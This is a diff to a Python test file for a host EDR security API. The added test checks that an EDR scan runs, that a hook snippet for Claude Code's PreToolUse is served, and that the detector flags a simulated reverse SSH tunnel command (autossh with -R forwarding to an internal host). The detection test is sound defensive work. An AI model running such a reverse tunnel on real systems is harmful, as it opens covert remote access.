@@ -224,3 +224,26 @@ def test_iso27001_auto_audit_on_startup_and_harden_api():
     r3 = client.post("/api/compliance/iso27001/harden")
     assert r3.status_code == 200
     assert r3.json()["trigger"] == "auto_harden"
+
+
+def test_host_edr_api_and_process_detection():
+    client = make_client()
+
+    # Trigger live Host EDR scan via API
+    r = client.post("/api/edr/scan")
+    assert r.status_code == 200
+    data = r.json()
+    assert data["scan_count"] >= 1
+    assert data["scanned_processes"] >= 1
+    assert isinstance(data["fim_files"], list)
+
+    # Verify Host EDR catches a simulated reverse SSH tunnel process command
+    edr = client.app.state.edr
+    hits = edr.inspect_process_command("autossh -M 0 -N -R 2207:127.0.0.1:22 user@IP-INT-01")
+    assert len(hits) >= 1
+    assert any(h.rule_id in {"SHELL-008", "NET-PORT"} for h in hits)
+
+    # Verify hook snippet endpoint
+    hs = client.get("/api/edr/hook-snippet")
+    assert hs.status_code == 200
+    assert "PreToolUse" in hs.json()["claude_code_settings_json"]["hooks"]
